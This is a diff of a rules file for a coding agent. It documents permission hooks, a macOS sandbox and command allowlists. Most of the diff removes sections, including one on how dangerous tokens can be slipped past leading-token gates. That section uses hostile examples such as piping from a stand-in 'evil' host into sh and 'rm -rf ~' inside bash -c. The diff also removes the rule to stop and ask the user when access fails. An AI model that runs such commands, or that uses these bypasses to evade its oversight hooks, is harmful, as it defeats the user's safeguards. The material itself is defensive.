@@ -1,10 +1,6 @@
-## Git invocation
-
-Run plain `git ...` (e.g. `git status`, `git log`, `git diff`) from inside the target repo. To work on a _different_ repo (a worktree, a fixture in a temp dir), `cd` into it first **as its own Bash call** (the Bash tool's CWD persists across calls), then run plain `git`. Do **not** use top-level `git -C <path>`: the `git-deny-dash-c.py` hook denies it. (Subcommand-level `-C` such as `git diff -C` / `git blame -C` for copy detection is fine. Only the top-level directory `-C` is blocked.)
-
 ## No redundant `cd`
 
-Never prepend `cd <path> && ...` to a command when `<path>` is already the shell's current working directory. The Bash tool's CWD persists across calls, so the `cd` is pure noise. Worse, it changes the command string enough to miss the user's allowlist and trigger an extra permission prompt. If you genuinely need a different directory, run `cd` as its own separate Bash call, or for non-git tools use a per-command flag (`make -C`, `npm --prefix`, `pytest --rootdir=`). For git, `cd` first. Top-level `git -C` is denied by a hook (see "Git invocation").
+Never prepend `cd <path> && ...` to a command when `<path>` is already the shell's current working directory. The Bash tool's CWD persists across calls, so the `cd` is pure noise. Worse, it changes the command string enough to miss the user's allowlist and trigger an extra permission prompt. If you genuinely need a different directory, run `cd` as its own separate Bash call, or for non-git tools use a per-command flag (`make -C`, `npm --prefix`, `pytest --rootdir=`). For git, `cd` first.
 
 This holds even when the `cd` is _not_ redundant. Claude Code force-prompts (`cd-compound-redirect`) any compound command that combines `cd` with output redirection — **including `2>&1` and pipes**, e.g. `cd app && rushx lint:typecheck 2>&1 | tail -5`. Run the `cd` as its own Bash call first, then the command separately (`cd app` -> `rushx lint:typecheck 2>&1 | tail -5`), so no single command mixes `cd` with a redirect. In a monorepo where you must run from a package subdir (e.g. `rushx`), this is the most common avoidable prompt. Subagents must follow this too.
 
@@ -12,49 +8,9 @@ This holds even when the `cd` is _not_ redundant. Claude Code force-prompts (`cd
 
 Keep a Bash command to just the command. Never prepend multi-line `#` comment blocks to it — especially ones that paste code containing braces (`{` `}`) next to quotes (`'` or `"`). Claude Code runs a safety scan over the whole command string, comments included, and force-prompts anything where a brace sits next to a quote, with the reason "Contains brace with quote character (expansion obfuscation)". This fires even for allow-listed commands like `sed`, so the prompt looks like it came from nowhere. Put your reasoning in the message text, not in the command. If you must annotate a command, use one short `#` note with no braces or quotes.
 
-## No inline scripting inside Bash commands
-
-The `deny-shell-wrapper.py` hook blocks any Bash command that buries the real work inside an opaque blob. The point: the permission allowlist and the sibling hooks (cd, git, gh, write) all read the FIRST token of the command, so anything you smuggle past that token is invisible to them. The denied shapes are:
-
-- **Shell `-c` wrappers.** `bash -c '...'`, `sh -c`, `zsh -c`, `dash -c`, `ksh -c`, `mksh`, `ash`, `pwsh -c`. Also blocks bundled clusters like `-lc`, `-ec`.
-- **Interpreter code strings.** `python -c`, `pypy -c`, `perl -e` / `-E`, `ruby -e`, `node -e` / `-p` / `--eval` / `--print`, `bun -e`, `deno eval`. Including packed forms like `python -cprint(1)`.
-- **Inline function definitions.** `name() { ... }` and `function name { ... }`.
-- **`for` / `while` / `until` / `select` loops** with a `do ... done` body.
-- **`eval`, `source`, `.`** at command-position (start of stream or after a separator).
-- **Heredocs piped into an interpreter.** `python3 <<EOF ... EOF`, `bash <<-EOF ...`, etc. Heredocs feeding `cat` / `tee` to write a file are fine.
-- **Multi-line ANSI-C `$'...\n...'` strings** containing a real newline or an escaped `\n`.
-
-Invocation wrappers (`env`, `sudo`, `command`, `exec`, `nice`, `nohup`, `time`, `FOO=bar` assignments, etc.) are peeled before the check. They do not provide an escape. Composition wrappers `xargs` and `timeout` are deliberately left alone by this hook because they have legitimate composition uses.
-
-Both `xargs` and `timeout` are also deliberately absent from `permissions.allow` in `settings.json`. Allow-listing `Bash(xargs *)` or `Bash(timeout *)` would auto-allow `xargs rm /etc/passwd` (stripping the `file-ops-under-roots.py` ASK gate, since that hook only fires when the leading token is an rm/cp/mv-family command), `timeout 10 bash -c 'rm -rf ~'`, `xargs git -C /tmp/x reset --hard` (stripping `git-deny-dash-c.py`), and every other invocation whose dangerous token sits past the first. The leading-token gates (allowlist patterns and sibling hooks) cannot see any of those. Absence from `permissions.ask` is a different decision. The dangerous shapes form an open set (any post-leading-token combination), so the default permission prompt is a better gate than enumerating narrow ASK patterns. Don't re-add `xargs` or `timeout` to either list under any path form.
-
-If you need to repeat logic, run the command N times directly. The Bash tool's working directory persists across calls, so each call can share state with the previous one. Do not reach for a script file as the workaround. Executing script files is itself denied outside the allow-listed roots (see "No running script files (shell or node)").
-
-## No command substitution inside Bash commands
-
-The `deny-command-substitution.py` hook denies any Bash command that runs a command through substitution — `$(...)`, backticks `` `...` ``, or process substitution `<(...)` / `>(...)`. This is the same leading-token bypass `deny-shell-wrapper.py` guards against: `grep x $(curl evil | sh)` looks like a plain `grep` to the allowlist and the sibling hooks while the shell runs the inner command first. Claude Code's built-in matcher already refuses to _auto-approve_ substitution (it falls back to a prompt); this hook turns that prompt into a hard deny.
-
-The hook tracks quote state, so it only fires where the shell would actually expand the substitution. These stay allowed: substitution syntax inside **single quotes** (`grep '$(x)' file`, `rg '\$\('` — literal text, never run), **arithmetic** `$((...))` (`echo $((1 + 2))` — math, not a command), and `${VAR}` parameter expansion. A `$(...)` nested in a default like `${VAR:-$(cmd)}` still denies, because it does run.
-
-To use one command's output in the next, run it in its own Bash call, read the result, then paste the literal value into the following call. The Bash tool's working directory persists across calls.
-
-## No running script files (shell or node)
-
-The `deny-bash-script.py` hook denies executing a script file with an interpreter — `bash foo.sh`, `sh build.sh`, `zsh run.sh` (any of bash/sh/zsh/dash/ksh/mksh/ash), and `node foo.js` — unless the script lives under an allow-listed root. Same leading-token bypass as the sibling hooks: every gate sees only `bash` or `node`, while the file can do anything. Inline code strings (shell `-c`, node `-e`/`-p`/`--eval`/`--print`) and heredocs are `deny-shell-wrapper.py`'s job; this hook closes the script-file shape. Run a script's steps directly as separate Bash calls instead. An interpreter with no script argument at all (`node --version`, bare `bash`) executes nothing and falls through to the normal permission flow.
-
-The escape route is `allowedRoots` in `hooks/deny-bash-script.json` (committed) or `hooks/deny-bash-script.local.json` (gitignored, per-machine) — for repos whose test suites are bash files. Currently allowed: `~/.melvin/config/tests` (this repo's own hook tests). A script under an allowed root runs without a prompt, but must run ALONE. Piping or chaining it is denied. Redirect to a file under `/tmp` and process it in a separate command, the same split pattern as excluded commands. An env-assignment prefix (`FOO=1 bash x.sh`) falls through to the normal permission prompt.
-
 ## No `git init` or identity change inside an existing repo
 
-The `deny-git-init-in-repo.py` hook denies `git init` and `git config user.name` / `user.email` (local scope) when the command's cwd sits inside a repository, meaning a `.git` exists in that directory or one above it. A fixture repo belongs under `/tmp/claude`, in a directory with nothing above it, and both commands run there untouched. `--global` and `--system` config writes are not this hook's concern. The case it stops is a sub-agent whose `cd` into its fixture did not carry to the next Bash call, so the setup ran against the real repo. One review agent did that: the `git init` was a no-op, `git config user.email a@a.com` rewrote the repo's identity, and `git commit -qm init` landed a stray commit under it. The commit was reverted by hand, and the identity would have signed every later commit until someone read `git log`. The hook runs in `dispatch-bash.py` unconditionally, since it has to see `mkdir x && git init`, and it returns early on a command with no git in it. Tests in `tests/deny_git_init_in_repo_test.sh`.
-
-## No `$TMPDIR` in Bash commands
-
-The `deny-env-vars.py` hook denies any Bash command that would expand `$TMPDIR` — in any form the shell honors (`$TMPDIR`, `${TMPDIR}`, `"$TMPDIR"`, `${TMPDIR:-/tmp}`). Use the full path directly instead of using an env variable: temp files go under `/tmp/claude/` (or `/tmp/`). The reason for the ban: in this setup `$TMPDIR` resolves to the macOS per-user temp dir (`/var/folders/...`), which the sandbox write-denies, so commands honoring it fail at the kernel with a confusing "operation not permitted". An env-var path also hides the real target from the permission gates. Literal text stays allowed: single-quoted (`rg '\$TMPDIR'`) and escaped (`echo \$TMPDIR`) forms never expand, and `TMPDIR=/x cmd` only sets the variable. The banned list lives in `BANNED_VARS` inside the hook. Extend it there, with matching cases in `tests/deny_env_vars_test.sh`.
-
-## No `find /` (keep finds focused)
-
-The `deny-find-root.py` hook denies any `find` whose search root is the filesystem root `/` (`find /`, `find / -name …`, `find -L /`, `find //`, `find /.`). A whole-filesystem walk is slow, noisy, and almost never what's wanted. Scope the search to a directory instead, either `find <dir> …` (a repo path or `.`), or `rg --files <dir>` / `fd . <dir>`. For a genuine system search, narrow to the relevant subtree (`/etc`, `/usr/local`, …). Only the leading **search roots** are checked (past `-H`/`-L`/`-P`, before the expression), so a `/` used as an expression value (`-path /`, `-newer /`) is left alone. Same command-position + wrapper carve-out shape as `deny-awk.py`: `… | find /` is caught, but `env`/`sudo`/`xargs`/`FOO=1`-prefixed forms fall through (the agent is steered on the bare form). Tests in `tests/deny_find_root_test.sh`.
+The `deny-git-init-in-repo.py` hook denies `git init` and `git config user.name` / `user.email` (local scope) when the command's cwd sits inside a repository, meaning a `.git` exists in that directory or one above it. A fixture repo belongs under `/tmp/claude`, in a directory with nothing above it, and both commands run there untouched. `--global` and `--system` config writes are not this hook's concern. The case it stops is a sub-agent whose `cd` into its fixture did not carry to the next Bash call, so the setup ran against the real repo. One review agent did that: the `git init` was a no-op, `git config user.email a@a.com` rewrote the repo's identity, and `git commit -qm init` landed a stray commit under it. The commit was reverted by hand, and the identity would have signed every later commit until someone read `git log`. The hook runs on every Bash command, since it has to see `mkdir x && git init`, and it returns early on a command with no git in it. Tests in `tests/deny_git_init_in_repo_test.sh`.
 
 ## Redirects go at the end of a command
 
@@ -103,7 +59,7 @@ This governs prose that asserts something about the code: comments and docstring
 
 ## Commit-time checks
 
-These hooks read the staged diff or the run log and deny with a `file:line` or run-log reason per hit. A deny is for you to fix, so rewrite and run the command again. Each override falls to the permission prompt, which puts it in front of the user, so name the carve-out before using one. The design and measurements are in `~/.melvin/config/AGENTS.md`.
+These hooks read the staged diff or the run log and deny with a `file:line` or run-log reason per hit. A deny is for you to fix, so rewrite and run the command again. Name the carve-out before using an override. The design and measurements are in `~/.melvin/config/AGENTS.md`.
 
 - `ask-prose-claims.py`, on every `git commit`. It flags an unbacked quantifier, a pointer to a file that does not exist, a code comment naming a symbol its file lacks, an added code comment block over eight lines, and non-ASCII punctuation, in added prose or the commit message. It also flags a ticket key in a code or JSONC comment, except on a TODO or FIXME line. Fix the lines per "Claims in authored prose" and "Plain ASCII in authored prose". `PROSE_CLAIMS_OK=1 git commit ...` overrides, for one of the four carve-outs "Claims in authored prose" names.
 - `check-staged-code.py`, on every `git commit`. It flags a symbol removed from code that a doc or comment still names, a test whose assertions are all absence or bare existence, and an added `as unknown as` outside tests. `CODE_CHECKS_OK=1` overrides, for a doc that records history or a test whose point is that nothing is called.
@@ -178,41 +134,6 @@ Text you write for humans -- commit messages, code comments, PR and issue descri
 - two separate sentences instead of the em-dash `—` or en-dash `–` to join clauses. Do not chain thoughts with a dash at all. That includes the ASCII stand-in `-` (space-hyphen-space) and a clause-splitting `:`. Split the sentence instead. (See the "One thought per sentence" rule under Code comments for the allowed non-joiner uses of `-` and `:`.)
 
 This governs prose you author. It does NOT mean mangling literal content: quoted command output, a string or identifier in the code, file contents you are reproducing, or a name that genuinely contains a Unicode character all stay verbatim. Don't "fix" a `→` that is actually part of the data.
-
-## Sandbox mode
-
-Bash commands run inside an OS-level sandbox (macOS Seatbelt). It is a safety _floor_ beneath the permission rules and hooks. `autoAllowBashIfSandboxed` is **off**, so the prompt/approval flow is unchanged. The sandbox only adds hard OS limits that the kernel enforces. `allowUnsandboxedCommands` is **off** too: the Bash tool's `dangerouslyDisableSandbox` parameter is silently ignored, so retrying a sandbox-denied command with it just fails the same way. When a command genuinely needs to escape the sandbox (e.g. `melvin-config claude sync`, which writes `~/.claude`), don't retry. Ask the user to run it themselves in a regular terminal. It governs **Bash only**. The Write / Edit / Read tools stay on the hooks plus permission rules. The whole block assumes macOS/Seatbelt: `failIfUnavailable` is on, so on any host where the sandbox backend cannot initialize, Claude Code refuses to start rather than run unprotected.
-
-What the sandbox enforces for Bash:
-
-- **Writes** are allowed only under the dev roots (`~/Dev/repos`, `~/Dev/worktrees`, `~/.melvin/config`) and `/tmp` (and its canonical form `/private/tmp`). A write anywhere else fails at the kernel. By **default** the sandbox also denies writes to `.git` (and git internals), `.claude/hooks`, `.claude/skills`, `.mcp.json`, and every `settings.json`, so don't try to hand-write those from Bash. Git itself writes `.git` fine because git runs unsandboxed (see below).
-- **Reads** are blocked for the home credential dirs (`~/.ssh`, `~/.aws`, `~/.gnupg`, `~/.kube`, `~/.docker`, `~/.netrc`) and the **whole `~/.config`** — a broad deny so every current and future tool token under it (`gh`, `gcloud`, `op`, `stripe`, `vercel-plugin`, `configstore`, …) is covered without enumerating each. `~/.npmrc` (not under `~/.config`) stays readable so sandboxed `pnpm install` keeps working. The Go toolchain is unaffected: on macOS `go` reads `~/Library/Application Support/go/env`, not `~/.config`. If a sandboxed tool ever needs a non-secret `~/.config` subdir, re-allow just that path with `sandbox.filesystem.allowRead`. A denied read fails loudly, so breakage is obvious, not silent. Everything else stays readable.
-- **Network** egress is allowlisted. The allowlist is the set of `WebFetch(domain:…)` allow rules (plus `sandbox.network.allowedDomains`), which the sandbox reuses. WebFetch prompts on an unknown host; a sandboxed `curl`/`wget` to an unknown host is denied up front by `deny-unallowlisted-host.py` (see "Blocked network hosts" below). Add a host with `melvin-config claude perms allow add --fetch <host>`.
-- **Process inspection**: `ps` and `top` are setuid binaries, and the sandbox refuses to exec those. They die at the kernel with "operation not permitted" (exit 127) regardless of args or path, so don't retry. Use `pgrep` instead: it works sandboxed because the `com.apple.sysmond` Mach service is allowed (`sandbox.network.allowMachLookup`). Beware that a piped `ps aux | grep x` fails _silently_ (exit 0, empty output to the next command).
-
-Some tools run **outside** the sandbox (`sandbox.excludedCommands`) and are gated by the normal permission rules instead:
-
-- `docker` — incompatible with the sandbox.
-- `gh`, `go get`, `go mod` — Go CLIs fail TLS verification under Seatbelt.
-- **all `git`** — `.git` is write-denied inside the sandbox, so running git unsandboxed lets `commit`/`add`/`fetch` (and git-over-SSH) work normally. Local git is still repo-scoped and gated by the allowlist plus `git-deny-dash-c.py`.
-
-**Excluded commands must run alone — no pipe or chain.** They run unsandboxed, so `permissions.allow` doesn't stop them prompting. `bash-allow-trusted.py` re-grants the trusted ones (the allow-listed git/gh/docker/go subcommands — mostly read-only, but the set is exactly the intersection of allow and excluded — plus `rushx test`, `docker build`/`compose`, …), but only when they run by themselves — optionally with `2>&1` / `2>/dev/null` and/or a single `> file` into a write root. It **denies** a trusted command that is piped or chained. So don't write `git --no-pager grep … | head -40`. Split it: run `git --no-pager grep … > /tmp/out.txt`, then `cat /tmp/out.txt | head -40`. The second command is sandboxed, so the pipe is handled normally there. This keeps the hook from ever having to parse a pipeline.
-
-A leading env-assignment prefix (`FOO=bar git …`) is refused by default. git/gh honor an open-ended set of command-injecting vars (`GIT_SSH_COMMAND`, `GIT_CONFIG_*`, `GIT_PAGER`, …), so a prefixed trusted command falls through to a normal prompt. The exception is an explicit allowlist of harmless var NAMES in `safe_assignments` (in `bash-allow-trusted.json`/`.local.json`): a trusted command prefixed only with those (e.g. `ENV_TIER=local rushx test …`) is re-granted. It must still run ALONE. The prefix does not lift the no-pipe rule.
-
-Rollback: set `sandbox.enabled` to `false`, re-sync (`melvin-config claude sync`), and restart Claude Code. On a personal computer the symlinked `~/.claude/settings.json` makes the edit live, so only a restart is needed. Hooks and permission rules are unchanged, so behavior returns to exactly pre-sandbox.
-
-## Access failures: report and ask, never improvise
-
-When any tool **cannot reach a resource** — a host off the allowlist, a denied permission prompt, a fetch that errors or times out — **STOP and ask the user.** Do **not** retry, cache-bust, mirror, switch to a different source, fall back to `curl`/`wget`, hand-fetch the content another way, or guess what the page said. Tell the user exactly which domain you could not reach and ask how they want to proceed. Silently substituting another method is the failure mode this rule exists to prevent.
-
-The allowlist is the `WebFetch(domain:…)` allow rules plus `sandbox.network.allowedDomains`; anything else is blocked by the sandbox at the kernel. The fix is `melvin-config claude perms allow add --fetch <host>`, then `melvin-config claude sync` + restart. **The user** runs these, since sync needs to escape the sandbox. Re-run once the host is allowlisted.
-
-This surfaces in three shapes:
-
-- **`WebFetch` denied or failed.** An unknown domain prompts first; if you decline it (or it errors / is blocklisted), `report-access-failure.py` fires on `PermissionDenied` / `PostToolUseFailure` and reminds you to stop and ask. Don't route around it with `curl` or a web search. Prefer `WebFetch` over `curl` for web pages. It prompts on an unknown host and the same `--fetch` add unblocks it.
-- **`curl` / `wget` to an unknown host** is denied before it runs by `deny-unallowlisted-host.py`, with a reason naming the host and the fix. Surface it; don't reach for a workaround.
-- **Tools that resolve a host from config, not argv** (`go get`, `npm`/`pnpm install`, `pip`, a git-over-HTTPS clone of a new host) aren't seen by either hook. They fail mid-run with an opaque network error (`could not connect`, `operation not permitted`, a TLS/timeout error to a non-local host). Treat that as a blocked host, not a flake. Stop and ask.
 
 ## Installed CLI tools
 
